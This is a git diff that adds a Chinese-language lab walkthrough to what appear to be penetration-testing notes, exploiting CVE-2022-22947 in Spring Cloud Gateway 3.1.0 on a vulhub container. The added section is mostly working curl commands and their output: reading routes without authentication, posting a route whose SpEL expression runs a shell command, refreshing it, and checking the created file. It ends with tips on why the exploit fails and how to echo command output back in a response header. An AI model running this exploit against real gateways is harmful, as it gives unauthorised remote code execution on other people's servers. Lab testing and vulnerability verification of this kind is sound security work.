@@ -12104,6 +12104,53 @@ curl -sI https://target/hacktest
 
 **验证完把路由删掉**：`DELETE /actuator/gateway/routes/hacktest` 再 `refresh`，别给客户留垃圾配置。
 
+## 实测：vulhub 3.1.0 上从读路由到落地文件
+
+环境：vulhub `spring/CVE-2022-22947`，Spring Cloud Gateway 3.1.0，8080 端口。
+
+**第一步，未认证读路由表：**
+
+```bash
+$ curl -s -o /dev/null -w "%{http_code}\n" http://127.0.0.1:8080/actuator/gateway/routes
+200
+```
+
+`/actuator` 根本身是 404，但 `/actuator/gateway/routes` 是 200——**别拿根路径的 404 当"没开 actuator"的结论。**
+
+**第二步，提交一条带 SpEL 的路由：**
+
+```bash
+$ curl -s -o /dev/null -w "%{http_code}\n" -X POST \
+    http://127.0.0.1:8080/actuator/gateway/routes/proof \
+    -H "Content-Type: application/json" \
+    -d '{"id":"proof","filters":[{"name":"AddResponseHeader","args":{"name":"X",
+         "value":"#{T(java.lang.Runtime).getRuntime().exec(\"touch /tmp/spel_proof\")}"}}],
+         "uri":"http://example.com"}'
+201
+```
+
+**第三步，刷新让路由生效：**
+
+```bash
+$ curl -s -o /dev/null -w "%{http_code}\n" -X POST http://127.0.0.1:8080/actuator/gateway/refresh
+200
+```
+
+**第四步，去容器里看文件：**
+
+```bash
+$ docker exec cve-2022-22947-spring-1 ls -l /tmp/spel_proof
+-rw-r--r-- 1 root root 0 Dec  3 15:39 /tmp/spel_proof
+```
+
+文件由容器内 `root` 创建，**这就是命令执行的硬证据**。
+
+### 三个只有真跑才知道的点
+
+1. **`201` + `200` 才是成功链路**。POST 路由返回 201（Created）、refresh 返回 200；任何一步 404，先怀疑路径拼错而不是漏洞不存在。
+2. **加了 `predicates` 反而看不到回显**。我一开始按网上的写法补了 `Path` 断言再请求 `/hacktest/foo`，结果请求被代理到上游 `example.com` 返回 404，`Result` 头始终不出现。**换成 `touch` 写文件验证最稳**，不依赖回显。
+3. **回显靠 `AddResponseHeader`，但求值时机在 refresh**。想拿命令输出，得用 `T(StreamUtils).copyToByteArray(...)` 把 stdout 读成字符串塞进响应头；只是想证明能执行，`touch` 一个文件就够，风险还更小。
+
 ## 打不通怎么查
 
 1. **`/actuator/gateway/routes` 回 404**：Actuator 端点没开，或路径被改，这条路结束。
